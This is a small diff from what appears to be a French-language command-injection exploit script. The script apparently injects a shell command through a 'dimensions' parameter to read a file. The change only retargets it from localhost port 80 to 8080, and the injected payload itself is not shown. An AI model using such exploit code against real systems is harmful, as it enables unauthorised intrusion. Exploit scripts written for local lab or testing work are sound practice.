@@ -5,7 +5,7 @@ Injecte une commande shell via le paramètre 'dimensions' pour lire le contenu d
 import re
 import requests
 
-TARGET_URL = "http://localhost:80"
+TARGET_URL = "http://localhost:8080"
 
 def exploit(base_url: str = TARGET_URL):
     print(f"[*] Début de l'exploitation Command Injection sur {base_url}...")
